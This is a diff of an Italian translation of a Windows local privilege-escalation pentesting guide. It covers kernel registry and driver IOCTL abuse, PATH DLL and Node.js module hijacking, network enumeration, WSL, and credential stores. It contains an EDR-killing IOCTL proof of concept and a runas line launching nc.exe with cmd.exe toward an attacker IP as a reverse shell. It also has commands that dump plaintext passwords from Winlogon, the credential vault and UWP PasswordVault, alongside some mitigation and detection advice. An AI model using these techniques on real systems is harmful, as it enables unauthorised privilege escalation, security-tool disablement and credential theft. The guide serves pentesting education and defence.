 
-Note pratiche sull’exploitation:
+Note pratiche per lo sfruttamento:
 
-- **Mitigazione da Windows 8 in poi**: se la query raggiunge un hive **non attendibile** con `RTL_QUERY_REGISTRY_DIRECT` ma senza `RTL_QUERY_REGISTRY_TYPECHECK`, i chiamanti del kernel vanno in crash con `KERNEL_SECURITY_CHECK_FAILURE (0x139)`. Per mantenere la sfruttabilità, cerca **chiavi scrivibili dall’attaccante all’interno di hive di sistema attendibili** invece di predisporre valori in `HKCU`.
-- **Preparazione in un hive attendibile**: usa NtObjectManager per enumerare i discendenti scrivibili di `\Registry\Machine` e ripeti la scansione con un token **low-integrity** duplicato per trovare le chiavi accessibili da contesti sandbox:<sup>[[26]](#references)</sup>
+- **Mitigazione di Windows 8 e versioni successive**: se la query raggiunge un **hive non attendibile** con `RTL_QUERY_REGISTRY_DIRECT` ma senza `RTL_QUERY_REGISTRY_TYPECHECK`, i chiamanti nel kernel subiscono un crash con `KERNEL_SECURITY_CHECK_FAILURE (0x139)`. Per mantenere sfruttabile la vulnerabilità, cercate **chiavi scrivibili dall'attaccante all'interno di hive di sistema attendibili** , invece di predisporre i valori in `HKCU`.
+- **Preparazione in un hive attendibile**: usate NtObjectManager per enumerare i discendenti scrivibili di `\Registry\Machine`, quindi ripetete la scansione con un token **a bassa integrità** duplicato per trovare le chiavi accessibili da contesti sandbox:<sup>[[26]](#references)</sup>
 
 ```powershell
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue
@@ -1167,25 +1169,25 @@ $token = Get-NtToken -Primary -Duplicate -IntegrityLevel Low
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue -Token $token
 ```
 
-- **`REG_QWORD`**: una scrittura diretta di 8 byte in un `int` da 4 byte corrompe i dati adiacenti sullo stack e può sovrascrivere parzialmente un puntatore a callback/funzione nelle vicinanze.
-- **`REG_SZ` / `REG_EXPAND_SZ`**: la modalità diretta prevede che `EntryContext` punti a una `UNICODE_STRING`. Se il codice prima carica un `REG_DWORD` controllato dall’attaccante in uno scalare sullo stack e poi riutilizza lo stesso buffer per una lettura di stringa, l’attaccante controlla `Length`/`MaximumLength` e influenza parzialmente il puntatore `Buffer`, ottenendo una scrittura nel kernel parzialmente controllata.
-- **`REG_BINARY`**: per dati binari di grandi dimensioni, la modalità diretta tratta il primo `LONG` in `EntryContext` come una dimensione del buffer con segno. Se una precedente lettura `REG_DWORD` lascia un valore **negativo** controllato dall’attaccante nello scalare riutilizzato, la successiva query `REG_BINARY` copia i byte dell’attaccante direttamente negli slot adiacenti sullo stack: spesso è il percorso più semplice per sovrascrivere completamente un puntatore a callback.
+- **`REG_QWORD`**: una scrittura diretta di 8 byte in un `int` di 4 byte corrompe i dati adiacenti sullo stack e può sovrascrivere parzialmente un puntatore a callback/funzione vicino.
+- **`REG_SZ` / `REG_EXPAND_SZ`**: in modalità diretta, `EntryContext` deve puntare a una `UNICODE_STRING`. Se il codice carica prima un `REG_DWORD` controllato dall'attaccante in una variabile scalare sullo stack e poi riutilizza lo stesso buffer per leggere una stringa, l'attaccante controlla `Length`/`MaximumLength` e può influenzare parzialmente il puntatore `Buffer`, ottenendo una scrittura nel kernel parzialmente controllata.
+- **`REG_BINARY`**: per i dati binari di grandi dimensioni, la modalità diretta considera il primo `LONG` in `EntryContext` come dimensione con segno del buffer. Se una precedente lettura di `REG_DWORD` lascia un valore controllato dall'autore dell'attacco **negativo** nello scalare riutilizzato, la query successiva di `REG_BINARY` copia direttamente i byte dell'attaccante negli slot adiacenti dello stack, spesso rappresentando il percorso più semplice per sovrascrivere completamente un puntatore di callback.
 
-Pattern di ricerca efficace: **letture eterogenee del registro nella stessa variabile sullo stack senza reinizializzarla**. Cerca `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, puntatori `EntryContext` riutilizzati e percorsi di codice in cui la prima lettura del registro determina se viene eseguita una seconda lettura.
+Schema di ricerca efficace: **letture eterogenee del registro nella stessa variabile dello stack senza reinizializzarla**. Cerca `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, puntatori `EntryContext` riutilizzati e percorsi di codice in cui la prima lettura del registro determina se ne viene eseguita una seconda.
 
-#### Abuso dell'assenza di FILE_DEVICE_SECURE_OPEN negli oggetti dispositivo (LPE + terminazione di EDR)
+#### <span class="translation-source-anchor" id="abusing-missing-file_device_secure_open-on-device-objects-lpe--edr-kill"></span>Abuso dell'assenza di FILE_DEVICE_SECURE_OPEN negli oggetti dispositivo (LPE + neutralizzazione dell'EDR)
 
-Alcuni driver di terze parti firmati creano il proprio oggetto dispositivo con un SDDL robusto tramite IoCreateDeviceSecure, ma dimenticano di impostare FILE_DEVICE_SECURE_OPEN in DeviceCharacteristics. Senza questo flag, la DACL sicura non viene applicata quando si apre il dispositivo tramite un percorso contenente un componente aggiuntivo, consentendo a qualsiasi utente non privilegiato di ottenere un handle usando un percorso dello spazio dei nomi come:<sup>[[14]](#references)</sup>
+Alcuni driver di terze parti firmati creano il proprio oggetto dispositivo con un SDDL rigoroso tramite IoCreateDeviceSecure, ma dimenticano di impostare FILE_DEVICE_SECURE_OPEN in DeviceCharacteristics. Senza questo flag, la DACL sicura non viene applicata quando si apre il dispositivo tramite un percorso contenente un componente aggiuntivo, consentendo a qualsiasi utente senza privilegi di ottenere un handle usando un percorso dello spazio dei nomi come:<sup>[[14]](#references)</sup>
 
 - \\ .\\DeviceName\\anything
 - \\ .\\amsdk\\anyfile (da un caso reale)
 
-Una volta che l'utente può aprire il dispositivo, è possibile abusare degli IOCTL privilegiati esposti dal driver per ottenere LPE e manomettere il sistema. Funzionalità osservate in casi reali:
+Una volta che un utente può aprire il dispositivo, è possibile abusare degli IOCTL privilegiati esposti dal driver per ottenere un'escalation dei privilegi (LPE) e manomettere il sistema. Esempi di funzionalità osservate nel mondo reale:
 - Restituire handle con accesso completo a processi arbitrari (furto di token / shell SYSTEM tramite DuplicateTokenEx/CreateProcessAsUser).
-- Lettura/scrittura raw del disco senza restrizioni (manomissione offline, trucchi di persistenza all'avvio).
-- Terminare processi arbitrari, inclusi Protected Process/Light (PP/PPL), consentendo di terminare AV/EDR dallo user land tramite il kernel.
+- Lettura/scrittura non limitata del disco grezzo (manomissione offline, trucchi di persistenza all'avvio).
+- Terminare processi arbitrari, inclusi i processi protetti e quelli leggeri (PP/PPL), consentendo di neutralizzare AV/EDR dallo spazio utente tramite il kernel.
 
-Schema PoC minimo (user mode):
+Schema PoC minimo (modalità utente):
 ```c
 // Example based on a vulnerable antimalware driver
 #define IOCTL_REGISTER_PROCESS  0x80002010
@@ -1198,62 +1200,62 @@ DeviceIoControl(h, IOCTL_REGISTER_PROCESS,  &me,     sizeof(me),     0, 0, 0, 0)
 DeviceIoControl(h, IOCTL_TERMINATE_PROCESS, &target, sizeof(target), 0, 0, 0, 0);
 ```
 
-Mitigazioni per gli sviluppatori
-- Imposta sempre FILE_DEVICE_SECURE_OPEN quando crei oggetti dispositivo che devono essere limitati da una DACL.
-- Convalida il contesto del chiamante per le operazioni privilegiate. Aggiungi controlli PP/PPL prima di consentire la terminazione di processi o la restituzione di handle.
-- Limita gli IOCTL (maschere di accesso, METHOD_*, convalida degli input) e valuta modelli brokered invece dei privilegi diretti del kernel.
+Misure di mitigazione per gli sviluppatori
+- Impostare sempre FILE_DEVICE_SECURE_OPEN quando si creano oggetti dispositivo che devono essere protetti da una DACL.
+- Convalidare il contesto del chiamante per le operazioni privilegiate. Aggiungere controlli PP/PPL prima di consentire la terminazione di processi o la restituzione di handle.
+- Limitare gli IOCTL (maschere di accesso, METHOD_*, convalida dell'input) e valutare modelli con broker invece di privilegi diretti nel kernel.
 
-Idee di rilevamento per i difensori
-- Monitora le aperture in user mode di nomi di dispositivi sospetti (ad es., \\ .\\amsdk*) e sequenze specifiche di IOCTL indicative di abuso.
-- Applica la blocklist di Microsoft per i driver vulnerabili (HVCI/WDAC/Smart App Control) e mantieni elenchi di autorizzazione e blocco personalizzati.
+Idee di rilevamento per i responsabili della difesa
+- Monitorare le aperture in modalità utente di nomi di dispositivi sospetti (ad es., \\ .\\amsdk*) e sequenze specifiche di IOCTL indicative di abuso.
+- Applicare la blocklist Microsoft dei driver vulnerabili (HVCI/WDAC/Smart App Control) e mantenere elenchi di autorizzazione/blocco propri.
 
 
-## PATH DLL Hijacking
+## <span class="translation-source-anchor" id="path-dll-hijacking"></span>DLL hijacking tramite PATH
 
-Se disponi di **permessi di scrittura in una cartella presente in PATH**, potresti riuscire a eseguire un hijack di una DLL caricata da un processo e **escalare i privilegi**.<sup>[[2]](#references)</sup>
+Se disponi di **autorizzazioni di scrittura in una cartella presente in PATH** , potresti riuscire a dirottare una DLL caricata da un processo e **innalzare i privilegi**.<sup>[[2]](#references)</sup>
 
-Verifica i permessi di tutte le cartelle in PATH:
+Controlla le autorizzazioni di tutte le cartelle incluse in PATH:
 
 ```bash
 for %%A in ("%path:;=";"%") do ( cmd.exe /c icacls "%%~A" 2>nul | findstr /i "(F) (M) (W) :\" | findstr /i ":\\ everyone authenticated users todos %username%" && echo. )
 ```
 
-Per maggiori informazioni su come sfruttare questo controllo:
+Per ulteriori informazioni su come sfruttare questo controllo:
 
 
 {{#ref}}
 dll-hijacking/writable-sys-path-dll-hijacking-privesc.md
 {{#endref}}
 
-## Hijacking della risoluzione dei moduli Node.js / Electron tramite `C:\node_modules`
+## <span class="translation-source-anchor" id="nodejs--electron-module-resolution-hijacking-via-cnode_modules"></span>Hijacking della risoluzione dei moduli di Node.js / Electron tramite `C:\node_modules`
 
-Questa è una variante del **percorso di ricerca non controllato di Windows** che interessa le applicazioni **Node.js** e **Electron** quando eseguono un import semplice come `require("foo")` e il modulo previsto **non è presente**.<sup>[[20]](#references)</sup>
+È una variante del **percorso di ricerca non controllato di Windows** che interessa le applicazioni **Node.js** ed **Electron** quando eseguono un'importazione senza percorso, ad esempio `require("foo")`, e il modulo previsto è **assente**.<sup>[[20]](#references)</sup>
 
-Node risolve i pacchetti risalendo l’albero delle directory e controllando le cartelle `node_modules` in ciascuna directory genitore. Su Windows, questa risalita può arrivare alla radice dell’unità, quindi un’applicazione avviata da `C:\Users\Administrator\project\app.js` potrebbe verificare:<sup>[[21]](#references)</sup>
+Node risolve i pacchetti risalendo l'albero delle directory e controllando le cartelle `node_modules` in ogni directory genitore. In Windows, questa risalita può raggiungere la radice dell'unità, perciò un'applicazione avviata da `C:\Users\Administrator\project\app.js` potrebbe arrivare a cercare in:<sup>[[21]](#references)</sup>
 
 1. `C:\Users\Administrator\project\node_modules\foo`
 2. `C:\Users\Administrator\node_modules\foo`
 3. `C:\Users\node_modules\foo`
 4. `C:\node_modules\foo`
 
-Se un **utente con privilegi limitati** può creare `C:\node_modules`, può inserire un file `foo.js` malevolo (o una cartella del pacchetto) e attendere che un **processo Node/Electron con privilegi più elevati** risolva la dipendenza mancante. Il payload viene eseguito nel contesto di sicurezza del processo vittima, quindi si verifica una **LPE** ogni volta che il target viene eseguito come amministratore, da un’attività pianificata elevata o da un wrapper di servizio, oppure da un’app desktop privilegiata avviata automaticamente.
+Se un **utente con privilegi limitati** può creare `C:\node_modules`, può inserirvi un file `foo.js` (o una cartella di pacchetto) malevolo e attendere che un **processo Node/Electron con privilegi più elevati** tenti di risolvere la dipendenza mancante. Il payload viene eseguito nel contesto di sicurezza del processo vittima, quindi si tratta di una **escalation dei privilegi locali (LPE)** quando il processo bersaglio viene eseguito come amministratore, da un'attività pianificata con privilegi elevati o da un wrapper di servizio, oppure da un'app desktop privilegiata avviata automaticamente.
 
 È particolarmente comune quando:
 
 - una dipendenza è dichiarata in `optionalDependencies`<sup>[[22]](#references)</sup>
-- una libreria di terze parti racchiude `require("foo")` in un blocco `try/catch` e continua in caso di errore
-- un pacchetto è stato rimosso dalle build di produzione, omesso durante il packaging o non è stato installato
-- il `require()` vulnerabile si trova in profondità nell’albero delle dipendenze anziché nel codice principale dell’applicazione
+- una libreria di terze parti racchiude `require("foo")` in un blocco `try/catch` e prosegue in caso di errore
+- un pacchetto è stato rimosso dalle build di produzione, escluso durante il packaging o non è stato installato
+- la chiamata vulnerabile a `require()` si trova in profondità nell'albero delle dipendenze, anziché nel codice principale dell'applicazione
 
-### Ricerca di target vulnerabili
+### <span class="translation-source-anchor" id="hunting-vulnerable-targets"></span>Ricerca di bersagli vulnerabili
 
 Usa **Procmon** per verificare il percorso di risoluzione:<sup>[[23]](#references)</sup>
 
-- Filtra per `Process Name` = eseguibile target (`node.exe`, l’EXE dell’app Electron o il processo wrapper)
+- Filtra per `Process Name` = eseguibile bersaglio (`node.exe`, l'EXE dell'app Electron o il processo wrapper)
 - Filtra per `Path` `contains` `node_modules`
-- Concentrati su `NAME NOT FOUND` e sull’apertura riuscita finale in `C:\node_modules`
+- Concentrati su `NAME NOT FOUND` e sull'apertura riuscita finale in `C:\node_modules`
 
-Schemi di revisione del codice utili nei file `.asar` estratti o nei sorgenti dell’applicazione:
+Schemi utili per la revisione del codice nei file `.asar` estratti o nei sorgenti dell'applicazione:
 
 ```bash
 rg -n 'require\\("[^./]' .
@@ -1262,10 +1264,10 @@ rg -n 'optionalDependencies' .
 rg -n 'try[[:space:]]*\\{[[:space:][:print:]]*require\\(' .
 ```
 
-### Exploitation
+### <span class="translation-source-anchor" id="exploitation"></span>Sfruttamento
 
-1. Identifica il **nome del pacchetto mancante** tramite Procmon o esaminando il codice sorgente.
-2. Crea la directory di ricerca root, se non esiste già:
+1. Individua il **nome del pacchetto mancante** tramite Procmon o l'analisi del codice sorgente.
+2. Crea la directory di ricerca nella radice, se non esiste già:
 
 ```powershell
 mkdir C:\node_modules
@@ -1279,21 +1281,21 @@ require("child_process").exec("calc.exe")
 module.exports = {}
 ```
 
-4. Attiva l’applicazione vittima. Se l’applicazione tenta `require("foo")` e il modulo legittimo è assente, Node potrebbe caricare `C:\node_modules\foo.js`.
+4. Avvia l'applicazione vittima. Se l'applicazione tenta `require("foo")` e il modulo legittimo è assente, Node potrebbe caricare `C:\node_modules\foo.js`.
 
-Esempi reali di moduli opzionali mancanti che rientrano in questo schema includono `bluebird` e `utf-8-validate`, ma la **technique** è la parte riutilizzabile: trova qualsiasi **bare import mancante** che un processo privilegiato Windows Node/Electron risolverà.
+Tra gli esempi reali di moduli facoltativi mancanti che rientrano in questo schema ci sono `bluebird` e `utf-8-validate`, ma la **tecnica** è ciò che si può riutilizzare: individua qualsiasi **importazione senza percorso mancante** che un processo Node/Electron privilegiato in Windows possa risolvere.
 
-### Idee per il rilevamento e l’hardening
+### <span class="translation-source-anchor" id="detection-and-hardening-ideas"></span>Idee per il rilevamento e l'irrigidimento della sicurezza
 
-- Genera un alert quando un utente crea `C:\node_modules` o vi scrive nuovi file/pacchetti `.js`.
-- Cerca processi ad alta integrità che leggono da `C:\node_modules\*`.
-- Includi tutte le dipendenze runtime in produzione e verifica l’uso di `optionalDependencies`.
-- Esamina il codice di terze parti alla ricerca di schemi silenziosi `try { require("...") } catch {}`.
-- Disabilita i controlli opzionali quando la libreria lo consente (ad esempio, alcune distribuzioni di `ws` possono evitare il controllo legacy di `utf-8-validate` con `WS_NO_UTF_8_VALIDATE=1`).
+- Genera un avviso quando un utente crea `C:\node_modules` o vi scrive nuovi file/pacchetti `.js`.
+- Cerca i processi ad alta integrità che leggono da `C:\node_modules\*`.
+- In produzione, includi tutte le dipendenze di runtime e verifica l’uso di `optionalDependencies`.
+- Esamina il codice di terze parti alla ricerca di pattern `try { require("...") } catch {}` silenziosi.
+- Disabilita i controlli opzionali, se la libreria lo supporta (ad esempio, alcune installazioni di `ws` possono evitare il controllo legacy di `utf-8-validate` con `WS_NO_UTF_8_VALIDATE=1`).
 
-## Rete
+## <span class="translation-source-anchor" id="network"></span>Rete
 
-### Condivisioni
+### <span class="translation-source-anchor" id="shares"></span>Condivisioni
 
 ```bash
 net view #Get a list of computers
@@ -1303,15 +1305,15 @@ net use x: \\computer\share #Mount the share locally
 net share #Check current shares
 ```
 
-### file hosts
+### <span class="translation-source-anchor" id="hosts-file"></span>file hosts
 
-Verifica la presenza di altri computer noti inseriti manualmente nel file hosts
+Verifica la presenza di altri computer noti elencati staticamente nel file hosts
 
 ```
 type C:\Windows\System32\drivers\etc\hosts
 ```
 
-### Interfacce di rete e DNS
+### <span class="translation-source-anchor" id="network-interfaces--dns"></span>Interfacce di rete e DNS
 
 ```
 ipconfig /all
@@ -1319,37 +1321,37 @@ Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
 Get-DnsClientServerAddress -AddressFamily IPv4 | ft
 ```
 
-### Porte aperte
+### <span class="translation-source-anchor" id="open-ports"></span>Porte aperte
 
-Verifica dall’esterno la presenza di **servizi con accesso limitato**
+Verifica dall’esterno la presenza di **servizi con restrizioni**
 
 ```bash
 netstat -ano #Opened ports?
 ```
 
-Per un listener locale, associa il PID al proprietario del processo, al percorso dell’eseguibile e a qualsiasi servizio o attività pianificata che lo avvii. Un servizio di controllo remoto può fornire accesso con l’account utente desktop solo se i controlli di autenticazione e dei comandi lo consentono. Un’applicazione TCP personalizzata eseguita con un account dotato di privilegi più elevati è un obiettivo di analisi distinto: il listener e il percorso del binario sono indizi passivi, mentre una possibile via di attacco tramite corruzione della memoria richiede l’analisi di quel preciso binario e dei relativi input raggiungibili. Se una porta esposta sembra appartenere a un processo di sistema, confrontala con [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) prima di attribuire il servizio backend; una regola di inoltro, da sola, non dimostra che la destinazione sia raggiungibile o vulnerabile.
+Per un listener locale, correla il suo PID con il proprietario del processo, il percorso dell’eseguibile e gli eventuali servizi o attività pianificate che lo avviano. Un servizio di controllo remoto può concedere accesso con l’identità del suo utente desktop solo se i controlli di autenticazione e dei comandi lo consentono. Un’applicazione TCP personalizzata eseguita con un account dotato di privilegi superiori è un obiettivo di analisi distinto: il listener e il percorso del binario sono indizi passivi, mentre per valutare una possibile corruzione della memoria autenticata occorre analizzare quel preciso binario e i relativi input raggiungibili. Se una porta esposta sembra appartenere a un processo di sistema, confrontala con [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) prima di attribuire il servizio backend; una regola di inoltro, da sola, non dimostra che la destinazione sia raggiungibile o vulnerabile.
 
-### Tabella di routing
+### <span class="translation-source-anchor" id="routing-table"></span>Tabella di routing
 
 ```
 route print
 Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex
 ```
 
-### Tabella ARP
+### <span class="translation-source-anchor" id="arp-table"></span>Tabella ARP
 
 ```
 arp -A
 Get-NetNeighbor -AddressFamily IPv4 | ft ifIndex,IPAddress,L
 ```
 
-### Regole del firewall
+### <span class="translation-source-anchor" id="firewall-rules"></span>Regole del firewall
 
 [**Consulta questa pagina per i comandi relativi al firewall**](../basic-cmd-for-pentesters.md#firewall) **(elencare le regole, creare regole, disattivare, disattivare...)**
 
-Altri[ comandi per l'enumerazione della rete qui](../basic-cmd-for-pentesters.md#network)
+Altri[ comandi per l’enumerazione della rete qui](../basic-cmd-for-pentesters.md#network)
 
-### Windows Subsystem for Linux (wsl)
+### <span class="translation-source-anchor" id="windows-subsystem-for-linux-wsl"></span>Sottosistema Windows per Linux (wsl)
 
 ```bash
 C:\Windows\System32\bash.exe
@@ -1358,7 +1360,7 @@ C:\Windows\System32\wsl.exe
 
 Il binario `bash.exe` si trova anche in `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe`
 
-Se ottieni i privilegi di root, puoi metterti in ascolto su qualsiasi porta (la prima volta che usi `nc.exe` per metterti in ascolto su una porta, una finestra GUI ti chiederà se `nc` può essere autorizzato dal firewall).
+Se ottieni l’accesso come utente root, puoi metterti in ascolto su qualsiasi porta (la prima volta che usi `nc.exe` per ascoltare su una porta, una finestra di dialogo ti chiederà se `nc` deve essere autorizzato dal firewall).
 
 ```bash
 wsl whoami
@@ -1369,13 +1371,13 @@ wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
 
 Per avviare facilmente bash come root, puoi provare `--default-user root`
 
-Puoi esplorare il filesystem `WSL` nella cartella `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
+Puoi esplorare il filesystem di `WSL` nella cartella `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
 
-L'utente Linux `root` all'interno di WSL non concede di per sé i diritti di Amministratore di Windows. Se l'identità Windows corrente può leggere il filesystem di una distribuzione, controlla i file della cronologia della shell (incluso `/root/.bash_history`) per individuare eventuali comandi che potrebbero aver registrato credenziali; l'escalation richiede comunque un account valido con privilegi superiori e un percorso di autenticazione consentito. Il layout `LocalState\rootfs` si applica alle installazioni WSL più vecchie; WSL 2 archivia comunemente la distribuzione in un [disco virtuale `ext4.vhdx`](https://learn.microsoft.com/en-us/windows/wsl/disk-space), quindi individua prima la distribuzione effettiva e il percorso di archiviazione. Evita di stampare i contenuti della cronologia durante l'enumerazione automatizzata.
+Essere `root` in Linux all'interno di WSL non conferisce di per sé i privilegi di amministratore di Windows. Se l'identità Windows corrente può leggere il filesystem di una distribuzione, esamina i file della cronologia della shell (incluso `/root/.bash_history`) per individuare comandi che potrebbero aver registrato credenziali; per ottenere privilegi più elevati serve comunque un account valido con privilegi superiori e un percorso di autenticazione consentito. La struttura `LocalState\rootfs` si applica alle installazioni WSL meno recenti; WSL 2 archivia comunemente la distribuzione in un [disco virtuale `ext4.vhdx`](https://learn.microsoft.com/en-us/windows/wsl/disk-space), quindi individua prima la distribuzione effettiva e il percorso di archiviazione. Evita di stampare i contenuti della cronologia durante l'enumerazione automatizzata.
 
-## Credenziali Windows
+## <span class="translation-source-anchor" id="windows-credentials"></span>Credenziali di Windows
 
-### Credenziali Winlogon
+### <span class="translation-source-anchor" id="winlogon-credentials"></span>Credenziali di Winlogon
 
 ```bash
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" 2>nul | findstr /i "DefaultDomainName DefaultUserName DefaultPassword AltDefaultDomainName AltDefaultUserName AltDefaultPassword LastUsedUsername"
@@ -1389,18 +1391,18 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDef
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDefaultPassword
 ```
 
-Considera `DefaultUserName` e `DefaultDomainName` come contesto dell'account, non come credenziali. Un valore `DefaultPassword` o `AltDefaultPassword` non vuoto è un dato di registro in testo in chiaro. Se `AutoAdminLogon=1` ma non è leggibile alcuna password in testo in chiaro, si tratta solo di un indizio: [Sysinternals Autologon può memorizzare la password come segreto LSA](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon) e le normali letture del registro non consentono di stabilire se quel segreto esista o possa essere recuperato. Esamina i diritti di accesso e la configurazione effettiva dell'accesso prima di segnalare un'esposizione di credenziali.
+Considera `DefaultUserName` e `DefaultDomainName` come informazioni contestuali dell'account, non come credenziali. Un valore non vuoto di `DefaultPassword` o `AltDefaultPassword` costituisce una scoperta di password in chiaro nel registro. Se `AutoAdminLogon=1` ma non è possibile leggere alcuna password in chiaro, è solo un indizio: [Sysinternals Autologon può archiviare la password come segreto LSA](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), e le normali letture del registro non consentono di stabilire se tale segreto esista o sia recuperabile. Esamina i diritti di accesso e la configurazione effettiva dell'accesso prima di segnalare un'esposizione di credenziali.
 
-### Gestione credenziali / Windows Vault
+### <span class="translation-source-anchor" id="credentials-manager--windows-vault"></span>Gestione credenziali / Vault di Windows
 
 Da [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
-Windows Vault memorizza le credenziali utente per server, siti web e altri programmi che **Windows** può usare per **accedere automaticamente gli utenti**. A prima vista, potrebbe sembrare che gli utenti possano memorizzare le credenziali per siti come Facebook, Twitter o Gmail e fare in modo che i browser accedano automaticamente, ma non funziona così.
+Windows Vault archivia le credenziali utente per server, siti web e altri programmi che **Windows** può usare per **accedere automaticamente come utenti**. A prima vista, potrebbe sembrare che gli utenti possano archiviare credenziali per siti come Facebook, Twitter o Gmail e far sì che i browser accedano automaticamente, ma non funziona così.
 
-Windows Vault memorizza le credenziali che Windows può usare per far accedere automaticamente gli utenti. Questo significa che qualsiasi **applicazione Windows che necessiti di credenziali per accedere a una risorsa** (un server o un sito web) **può utilizzare Credential Manager** e Windows Vault, e usare le credenziali fornite invece di chiedere agli utenti di inserire ogni volta nome utente e password.
+Windows Vault archivia le credenziali che Windows può usare per far accedere automaticamente gli utenti, il che significa che qualsiasi **applicazione Windows che necessita di credenziali per accedere a una risorsa** (un server o un sito web) **può usare questa Gestione credenziali** e Windows Vault, servendosi delle credenziali fornite invece di chiedere continuamente agli utenti di inserire nome utente e password.
 
-A meno che le applicazioni non interagiscano con Credential Manager, non credo sia possibile per loro usare le credenziali associate a una determinata risorsa. Quindi, se la tua applicazione vuole usare il vault, dovrebbe in qualche modo **comunicare con Credential Manager e richiedere le credenziali per quella risorsa** dal vault di archiviazione predefinito.
+A meno che le applicazioni non interagiscano con Gestione credenziali, non credo sia possibile per loro usare le credenziali di una determinata risorsa. Quindi, se la tua applicazione vuole usare il vault, dovrebbe in qualche modo **comunicare con Gestione credenziali e richiedere le credenziali per quella risorsa** dal vault di archiviazione predefinito.
 
-Usa `cmdkey` per elencare le credenziali memorizzate nel computer.
+Usa `cmdkey` per elencare le credenziali archiviate nel computer.
 
 ```bash
 cmdkey /list
@@ -1410,25 +1412,25 @@ Currently stored credentials:
  User: WORKGROUP\Administrator
 ```
 
-Poi puoi usare `runas` con l'opzione `/savecred` per utilizzare le credenziali salvate. L'esempio seguente richiama un binario remoto tramite una condivisione SMB.
+Puoi quindi usare `runas` con l'opzione `/savecred` per utilizzare le credenziali salvate. L'esempio seguente richiama un file binario remoto tramite una condivisione SMB.
 
 ```bash
 runas /savecred /user:WORKGROUP\Administrator "\\10.XXX.XXX.XXX\SHARE\evil.exe"
 ```
 
-Utilizzo di `runas` con credenziali fornite.
+Uso di `runas` con un insieme di credenziali fornito.
 
 ```bash
 C:\Windows\System32\runas.exe /env /noprofile /user:<username> <password> "c:\users\Public\nc.exe -nc <attacker-ip> 4444 -e cmd.exe"
 ```
 
-Nota che puoi usare mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html) oppure il [modulo Powershell di Empire](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1).
+Tieni presente che mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html), oppure il [modulo Powershell di Empire](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1).
 
-### UWP PasswordVault / Credential Locker
+### <span class="translation-source-anchor" id="uwp-passwordvault--credential-locker"></span>UWP PasswordVault / Gestione credenziali
 
-Le moderne applicazioni UWP di Windows, Microsoft Edge e i moderni servizi di sistema memorizzano token di autenticazione e password in chiaro all'interno di `PasswordVault` della Universal Windows Platform (UWP) (esposto anche come `Web Credentials` in `vaultcmd`). Questo spazio di archiviazione è isolato per sessione e può essere decrittato nativamente senza privilegi amministrativi o `SeDebugPrivilege`.
+Le moderne applicazioni UWP di Windows, Microsoft Edge e i servizi di sistema moderni archiviano token di autenticazione e password in testo semplice all'interno di `PasswordVault` della Universal Windows Platform (UWP) (esposto anche come `Web Credentials` in `vaultcmd`). Questo spazio di archiviazione è isolato per sessione e può essere decrittato nativamente senza privilegi amministrativi o `SeDebugPrivilege`.
 
-Esegui questo comando PowerShell all'interno della sessione attiva dell'utente per eseguire istantaneamente il dump e decrittare tutti i nomi utente e le password in chiaro memorizzati:
+Esegui questo comando PowerShell all'interno della sessione attiva dell'utente per estrarre e decrittare immediatamente tutti i nomi utente e le password in testo semplice archiviati:
 
 ```ps1
 [void][Windows.Security.Credentials.PasswordVault,Windows.Security.Credentials,ContentType=WindowsRuntime]; $v = New-Object Windows.Security.Credentials.PasswordVault; $v.RetrieveAll() | ForEach-Object { try { $_.RetrievePassword(); $_ } catch {} } | Select-Object Resource, UserName, Password | Format-List
@@ -1436,20 +1438,20 @@ Esegui questo comando PowerShell all'interno della sessione attiva dell'utente p
 
 ### DPAPI
 
-La **Data Protection API (DPAPI)** fornisce un metodo per la cifratura simmetrica dei dati, utilizzato principalmente all'interno del sistema operativo Windows per cifrare in modo simmetrico le chiavi private asimmetriche. Questa cifratura sfrutta un segreto dell'utente o del sistema per contribuire in modo significativo all'entropia.
+La **Data Protection API (DPAPI)** fornisce un metodo per la crittografia simmetrica dei dati, utilizzato soprattutto nel sistema operativo Windows per la crittografia simmetrica delle chiavi private asimmetriche. Questa crittografia sfrutta un segreto dell'utente o del sistema per contribuire in modo significativo all'entropia.
 
-**DPAPI consente di cifrare le chiavi tramite una chiave simmetrica derivata dai segreti di accesso dell'utente**. Negli scenari che prevedono la cifratura del sistema, utilizza i segreti di autenticazione del dominio del sistema.
+**DPAPI consente di crittografare le chiavi mediante una chiave simmetrica derivata dai segreti di accesso dell'utente**. Nei casi che coinvolgono la crittografia di sistema, utilizza i segreti di autenticazione del dominio del sistema.
 
